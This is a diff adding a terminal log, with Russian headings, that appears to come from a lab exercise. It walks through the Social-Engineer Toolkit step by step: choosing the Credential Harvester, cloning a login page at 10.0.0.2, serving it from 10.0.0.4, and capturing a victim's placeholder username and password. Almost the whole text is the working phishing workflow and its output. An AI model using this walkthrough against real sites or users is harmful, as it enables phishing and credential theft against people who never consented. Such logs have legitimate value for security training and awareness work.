@@ -1,0 +1,79 @@
+=== Запуск Social-Engineer Toolkit (SET) на атакующем ===
+setoolkit
+
+ Select from the menu:
+
+   1) Social-Engineering Attacks
+   2) Penetration Testing (Fast-Track)
+   3) Third Party Modules
+   4) Update the Social-Engineer Toolkit
+   5) Update SET configuration
+   6) Help, Credits, and About
+
+  99) Exit the Social-Engineer Toolkit
+
+set> 1
+
+ Select from the menu:
+
+   1) Spear-Phishing Attack Vectors
+   2) Website Attack Vectors
+   3) Infectious Media Generator
+   4) Create a Payload and Listener
+   5) Mass Mailer Attack
+   6) Arduino-Based Attack Vector
+   7) Wireless Access Point Attack Vector
+   8) QRCode Generator Attack Vector
+   9) Powershell Attack Vectors
+  10) Third Party Modules
+
+  99) Return back to the main menu.
+
+set> 2
+
+   1) Java Applet Attack Method
+   2) Metasploit Browser Exploit Method
+   3) Credential Harvester Attack Method
+   4) Tabnabbing Attack Method
+   5) Web Jacking Attack Method
+   6) Multi-Attack Web Method
+   7) HTA Attack Method
+
+  99) Return back to the main menu.
+
+set:webattack> 3
+
+   1) Web Templates
+   2) Site Cloner
+   3) Custom Import
+
+  99) Return back to the Webattack Menu
+
+set:webattack> 2
+
+[-] SET supports both HTTP and HTTPS
+[-] Example: http://www.thisisafakesite.com
+set:webattack> IP address for the POST back in Harvester/Tabnabbing [10.0.0.4]: 10.0.0.4
+[-] SET supports both HTTP and HTTPS
+[-] Example: http://www.thisisafakesite.com
+set:webattack> Enter the url to clone: http://10.0.0.2/index.php
+
+[*] Cloning the website: http://10.0.0.2/index.php
+[*] This could take a little bit...
+
+The best way to use this attack is if username and password form
+fields are available. Regardless, this captures all POSTs on a website.
+
+[*] You may need to copy /var/www/* into /var/www/html depending on where your directory structure is.
+Press {return} if you understand what we're saying here.
+
+[*] The Social-Engineer Toolkit Credential Harvester Attack
+[*] Credential Harvester is running on port 80
+[*] Information will be displayed to you as it arrives below:
+
+=== Жертва заходит на клонированный сайт (10.0.0.4) и вводит данные ===
+[*] WE GOT A HIT! Printing the output:
+PARAM: username=victim_user
+PARAM: password=victim_password123
+[*] POSSIBLE USERNAME FIELD FOUND: username=victim_user
+[*] POSSIBLE PASSWORD FIELD FOUND: password=victim_password123
